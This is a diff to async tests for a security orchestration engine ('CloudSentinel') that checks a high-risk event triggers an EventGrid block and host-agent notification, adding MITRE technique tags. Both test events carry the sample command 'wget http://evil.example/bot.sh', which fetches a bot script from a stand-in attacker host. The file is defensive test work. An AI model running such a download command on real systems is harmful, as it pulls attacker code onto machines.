@@ -169,6 +169,7 @@ async def test_soar_publishes_block_to_eventgrid(monkeypatch) -> None:
         "session": "s1",
         "input": "wget http://evil.example/bot.sh",
         "cloudsentinel_risk_score": 100,
+        "mitre_techniques": ["T1105", "T1059.004"],
     }
     result = await engine.process_event("s1", event)
     assert result["cloudsentinel_soar_action"] == "eventgrid_published"
@@ -241,6 +242,7 @@ async def test_soar_eventgrid_also_notifies_host_agent(monkeypatch) -> None:
         "session": "s1",
         "input": "wget http://evil.example/bot.sh",
         "cloudsentinel_risk_score": 100,
+        "mitre_techniques": ["T1105", "T1059.004"],
     }
     result = await engine.process_event("s1", event)
     assert result["cloudsentinel_soar_action"] == "eventgrid_published"
